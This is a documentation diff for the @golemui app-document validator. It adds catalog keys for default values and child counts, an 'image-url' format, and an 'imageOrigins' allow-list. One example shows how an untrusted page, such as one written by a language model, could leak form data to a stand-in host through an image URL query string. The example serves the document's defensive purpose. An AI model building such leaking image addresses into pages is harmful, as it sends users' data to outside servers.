@@ -43,8 +43,8 @@ The JSON Schema of the format is the raw file `@golemui/apps/schemas/app.schema.
 A catalog lists the widget types that an app can use. Three types describe it:
 
 - `AppCatalog` maps each widget type to its entry.
-- `AppCatalogEntry` is the entry of one widget type: its `kind`, the `events` that the widget sends, the shape of each prop in `props`, the `required` props, the props that another prop needs in `dependentRequired`, and the named shapes in `$defs`. An entry with no `props` says nothing about the props of its type.
-- `AppPropShape` is the shape of the value of a prop. It uses keywords of JSON Schema, each with its meaning of draft 2020-12: `type`, `enum`, `const`, `anyOf`, `$ref`, `minLength`, `maxLength`, `pattern`, `minimum`, `maximum`, `exclusiveMinimum`, `exclusiveMaximum`, `items`, `minItems`, `maxItems`, `properties`, `required`, `additionalProperties`, `minProperties` and `maxProperties`. A shape has no other keyword. A `$ref` names a shape in `$defs` of the same entry, so a shape can contain itself.
+- `AppCatalogEntry` is the entry of one widget type: its `kind`, the `events` that the widget sends, the shape of each prop in `props`, the `required` props, the props that another prop needs in `dependentRequired`, and the named shapes in `$defs`. An entry with no `props` says nothing about the props of its type. The entry of an input can also have `defaultValue`, the shape of its first value. The entry of a layout can also have `minChildren` and `maxChildren`, the limits for the number of its children. An entry with none of these keys says nothing about them.
+- `AppPropShape` is the shape of a value that a document writes: the value of a prop, or the first value of an input. It uses keywords of JSON Schema, each with its meaning of draft 2020-12: `type`, `enum`, `const`, `anyOf`, `$ref`, `minLength`, `maxLength`, `pattern`, `minimum`, `maximum`, `exclusiveMinimum`, `exclusiveMaximum`, `items`, `minItems`, `maxItems`, `properties`, `required`, `additionalProperties`, `minProperties`, `maxProperties` and `format`. The only `format` is `image-url`, which marks a text as the address of an image. It stands on the shape of the text itself, which has the `type` `string` and no `array` and no `object` beside it. A list of addresses has it in `items`. JSON Schema does not have this format, so a host that also reads the shapes with Ajv adds the option `formats: { 'image-url': true }`. A shape has no other keyword. A `$ref` names a shape in `$defs` of the same entry, so a shape can contain itself.
 
 Two rules hold for every prop, and an entry does not repeat them. A text that is exactly one `{{ }}` can stand in place of the value. A key with a state suffix, such as `zoom.compact`, has the shape of `zoom`. The prop `template` of a `repeater` follows neither rule, because its value is always a layout widget.
 
@@ -64,7 +64,14 @@ const catalog: AppCatalog = {
       mode: { enum: ['road', 'satellite'] },
     },
     required: ['zoom'],
+    defaultValue: { type: 'string', minLength: 1 },
   },
+  'acme-photo': {
+    kind: 'display',
+    events: [],
+    props: { src: { type: 'string', format: 'image-url' } },
+  },
+  'acme-split': { kind: 'layout', events: [], minChildren: 2, maxChildren: 2 },
 };
 ```
 
@@ -92,6 +99,8 @@ The result has the form of the result of the decoder, and its list of issues has
 
 - The `type` of a widget is a type of the catalog (`UNKNOWN_WIDGET_TYPE`), and its `kind` is the kind of its catalog entry.
 - A key of `props` is a prop of the entry, its value fits the shape of the prop, and each prop that the entry needs is there. A text that is exactly one `{{ }}` passes for every shape.
+- The `defaultValue` of an input fits the shape `defaultValue` of the entry, also inside a list or an object. `null` is a value like each other one, and most inputs refuse it. An input with no first value has no key `defaultValue`.
+- A layout with children has at least `minChildren` and at most `maxChildren` of them. An empty `children` always passes. Each written child counts, also one that `include` or `exclude` hides.
 - A `uid` has only the characters A-Z, a-z, 0-9, `_` and `-`, with a letter first, and it is not the name of a member of every JavaScript object, such as `toString`. The name of a widget is its `uid`, and the name of an input with no `uid` is its `path`. Two widgets of a page cannot have one name (`DUPLICATE_NAME`).
 - The name of a state is one or more names of the form of a uid, joined by `:`, such as `register:adult`. A state in the suffix of a key (`label.business`), in `include.in` or in `exclude.from` is a state of `states` (`UNKNOWN_STATE`).
 - A key of `on` is an event of the entry, with or without a state suffix (`UNKNOWN_EVENT`). Its value holds no `{{ }}`.
@@ -108,7 +117,7 @@ The function also checks each expression of the page body. It does not evaluate 
 - A form gives the `default` of a translation unchanged to the translator of the host. So this text can hold a placeholder of the translator, such as `Hello {{name}}`. A `{{ }}` with a name that starts with `$`, such as `{{ $form.name }}`, is an issue there (`INVALID_VALUE`).
 - A name of an expression starts with `$`, or it is a parameter of an arrow function. A name such as `form` or `Math` does not exist (`ROOT_NOT_ALLOWED`). `$item` and `$index` stand only in the row template of a repeater.
 
-A catalog says nothing about the type of a `defaultValue` and the number of `children`, so the validator does not check them.
+The function does not check the shape of a `defaultValue` or the number of `children` when the entry has no key for it. It does not compare the `defaultValue` of a repeater with the inputs of its row.
 
 A fault of an option makes the function throw a `TypeError` whose message lists the faults. Examples are a shape of the catalog with an unknown keyword, and a name in `allowedWidgets` that is no type of the catalog. A key of the options with another name is also a fault, so a typing mistake such as `allowedWidget` gets a message. The options:
 
@@ -117,7 +126,27 @@ A fault of an option makes the function throw a `TypeError` whose message lists 
 - `hostEvents` lists the events of the host, such as `{ saveStarted: {}, countriesNeeded: { events: ['load'] } }`. A value of `on` is then one of these names (`UNKNOWN_HOST_EVENT`). A page body has no handlers, so a reference such as `handlers.save` is an unknown host event. A host event with a list `events` handles only those widget events, and a host event with no list handles every widget event except `load` (`HOST_EVENT_NOT_ALLOWED`). With no `hostEvents`, the function checks no name of a host event, and it reports each `load` key. An item of `events` is the name of an event of a catalog entry, with no state suffix: a host event that lists `click` also handles `click.busy`.
 - `validators` lists the validator types of the host, such as `{ string: {}, number: {}, custom: { rules: ['required', 'vat'] } }`. The `type` of a validator of an input is then one of these names (`UNKNOWN_VALIDATOR`). A type with a list `rules` takes only those keys beside `type`, so the list has every key that the type can have, also `required`. The function does not compare the value of a rule, so it does not check a validator inside another validator. With no `validators`, the function checks no name of a type and of a rule. It checks the expressions of a validator in each case.
 - `functions` lists the functions of the host, such as `{ today: {}, sumOf: { args: [{ name: 'lines', schema: { type: 'array' } }] } }`. A read of `$fn` is then one of these names (`UNKNOWN_FUNCTION`). For a function with `args`, a call gives the args in their order: no arg is missing unless it has `optional: true`, and no arg is too many. An arg that the expression writes out, such as `1` or `'EUR'`, has the type of its `schema`, with the keywords that the option `requests` of `validateAppDocument` reads. The function does not check an arg that the expression reads or computes. An arg after an optional arg is optional too. With no `functions`, the function checks no read of `$fn`.
+- `imageOrigins` lists the origins from which images can load, such as `['https://cdn.example.com', 'http://localhost:4200']`. An origin is the scheme, the server and a port that is not the default one, with no path and no wildcard. The next section has the rules. With no `imageOrigins`, the function checks no address of an image.
 - `scopeRoots` lists the names of the scope roots that the host gives to the page, each with no `$`, such as `['meta']`. An expression then reads only the roots of a form (`$form`, `$errors`, `$formIsInvalid`, `$fn`, `$log`, and `$item` and `$index` in a row template) and `$<name>` for each name of the list (`ROOT_NOT_ALLOWED`). So an expression with `$meta` needs `scopeRoots: ['meta']`. A name that each form has, such as `form`, is a fault of the list. With no `scopeRoots`, the function checks no name that starts with `$`, except `$item` and `$index` outside a row template.
+
+### The addresses of images
+
+A browser sends a request to the server of each image. So a page from a source that the host does not trust, such as a language model, can send data to another server in the address of an image: `https://a.example.com/x.png?name={{ $form.name }}`. With the option `imageOrigins`, the function checks each text that the catalog marks with `format: 'image-url'` (`ORIGIN_NOT_ALLOWED`):
+
+- An address with a server needs an origin of the list. An address such as `//cdn.example.com/photo.png` has no scheme, and it needs its server in the list with `https` or with `http`. An address that writes out the server of the page itself also needs that origin in the list.
+- An address with no scheme and no server, such as `/photo.png`, passes. It loads from the page itself.
+- A `data:` address of an image passes, because it sends no request. A `data:` address of another type and each other scheme, such as `blob:`, do not pass.
+- An empty list allows no origin, so each address with a server gets an issue, also `https://{{ $form.host }}/photo.png`.
+
+The function does not know the result of an expression. It checks the text before the first `{{`, and it gives an issue only when no result of the expression can make the address right. So `{{ $form.photo }}` passes. `https://{{ $form.host }}/photo.png` and `https://cdn.example.com{{ $form.path }}` pass when the list has an origin with `https`.
+
+The function does not check these addresses:
+
+- An image inside a Markdown text, and the `href` of a link.
+- An address in the data of the form, such as in the `defaultValue` of a repeater or of an input around the image, in a step `formData` and in the `data` of a step `openDialog`.
+- An address that a step `formProp` sets for a widget after the first 100 pages and dialogs that run the handler.
+
+So the list finds mistakes in a page, and it does not replace the protection of the browser. A host that shows pages from a source that it does not trust also sets the directive `img-src` of its Content Security Policy to `'self'`, `data:` and the same origins.
 
 ## The validator of a document
 
@@ -155,7 +184,7 @@ The function first checks the form of the document, as `decodeAppDocument` does.
 - The args of a source and of a step `request` fit the schema of the request: the name of each arg, each arg that the request needs, and the type of each value that the document writes out. A text that is exactly one `{{ }}` passes for every type.
 - A list `pick` of a source has one key or more. No key has a dot or a `{{ }}`, and no key is `__proto__`, `constructor` or `prototype`. A source with `ssr: true` is one that a page loads when it opens.
 - The `path` of a step `set` names a key that `app` declares, or a place below one (`UNKNOWN_APP_KEY`). The `path` of a step `formData` and each key of `issues` of a step `formErrors` are keys joined by single dots. None of these paths holds a `{{ }}` or has a key `__proto__`, `constructor` or `prototype`.
-- The `uid` of a step `formProp` is the name of a widget of each page and each dialog that runs the handler (`UNKNOWN_WIDGET`). For a step with `when`, one page or dialog with that widget is enough. The function compares the first 100 pages and dialogs. The `prop` is the name of a prop with no state suffix. The `uid` and the `prop` hold no `{{ }}`. The `prop` is a prop of the type of that widget in the catalog (`UNKNOWN_KEY`), and a `value` that the document writes out fits the shape of the prop. A `value` that is exactly one `{{ }}`, and a list or an object that holds a `{{ }}`, pass for every shape. A text with a `{{ }}` and other characters, such as `{{ $event.data.hour }}:00`, passes for each shape that allows a text. A step cannot set the prop `template` of a repeater.
+- The `uid` of a step `formProp` is the name of a widget of each page and each dialog that runs the handler (`UNKNOWN_WIDGET`). For a step with `when`, one page or dialog with that widget is enough. The function compares the first 100 pages and dialogs. The `prop` is the name of a prop with no state suffix. The `uid` and the `prop` hold no `{{ }}`. The `prop` is a prop of the type of that widget in the catalog (`UNKNOWN_KEY`), and a `value` that the document writes out fits the shape of the prop. A `value` that is exactly one `{{ }}`, and a list or an object that holds a `{{ }}`, pass for every shape. A text with a `{{ }}` and other characters, such as `{{ $event.data.hour }}:00`, passes for each shape that allows a text. With `imageOrigins`, each address of an image in the `value` follows the rules of a page (`ORIGIN_NOT_ALLOWED`) for each widget with that name, also when the step has a `when`. A step cannot set the prop `template` of a repeater, also with a `when`.
 - The `name` of a step `emit` is a host event (`UNKNOWN_HOST_EVENT`). It holds no `{{ }}`.
 
 The function checks the expressions of the whole document with the rules of a page. A document says which names each place reads, so a name that starts with `$` is one of these (`ROOT_NOT_ALLOWED`):
